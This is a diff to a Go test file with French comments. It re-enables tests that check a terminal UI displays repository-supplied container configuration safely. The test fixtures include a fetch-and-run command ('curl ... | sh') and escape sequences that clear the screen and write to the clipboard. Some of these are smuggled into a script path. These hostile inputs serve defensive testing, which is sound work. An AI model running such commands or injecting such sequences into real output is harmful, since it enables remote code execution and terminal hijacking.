@@ -45,7 +45,6 @@ func guardModel215(t *testing.T, backend string) (model, string) {
 }
 
 func TestGardeALOuvertureEnConteneur215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	m, d := guardModel215(t, "pod")
 	m = m.openSelected()
 	if m.form.mode != formTrust || m.form.trust == nil || m.form.trustPath != d {
@@ -161,7 +160,6 @@ func TestRevoirDepuisF2215(t *testing.T) {
 // Chaque champ venu du dépôt est rendu sans séquence de terminal : image, paquets, setup, on_start, montages, source,
 // nom du projet, image choisie.
 func TestRenduSansSequencesTousLesChamps215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	m, _ := guardModel215(t, "pod")
 	m = m.openSelected()
 	bad := "\x1b[2J\x1b]52;c;ZXZpbA==\x07\x9b31m"
@@ -189,7 +187,6 @@ func TestRenduSansSequencesTousLesChamps215(t *testing.T) {
 // Commande longue affichée EN ENTIER (retour à la ligne, jamais tronquée), packages_by_manager et champs watch / local /
 // prefer visibles, caractères bidirectionnels et invisibles neutralisés — résumé comme fichiers bruts, largeur étroite.
 func TestRenduCompletEtBidi215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	m, _ := guardModel215(t, "pod")
 	m = m.openSelected()
 	long := "apt-get install -y " + strings.Repeat("paquet-tres-long-", 20) + "FIN-DE-COMMANDE"
@@ -286,7 +283,6 @@ func TestRegistreIllisibleCoque215(t *testing.T) {
 // Scripts du dépôt appelés par setup / on_start : liste + avertissement « non couvert par l'approbation » dans la coque,
 // à toutes les largeurs, sans séquence de terminal ; rien quand il n'y en a pas.
 func TestRenduScriptsDuDepot215(t *testing.T) {
-	t.Skip("v8-RIEN-A-PERDRE LOT-1.4 : registre commun trust.json supprimé (approbation = sceau HMAC de l'identité) ; à réécrire sur le sceau")
 	m, d := guardModel215(t, "pod")
 	_ = os.WriteFile(core.EnvPath(d), []byte("image: debian:12\nsetup:\n  - ./scripts/install.sh\non_start:\n  - \"python3 tools/\\e[2Jgen.py\"\n  - curl https://example.org/x.sh | sh\n"), 0o644)
 	_ = core.ReviewEnvTrust(d)
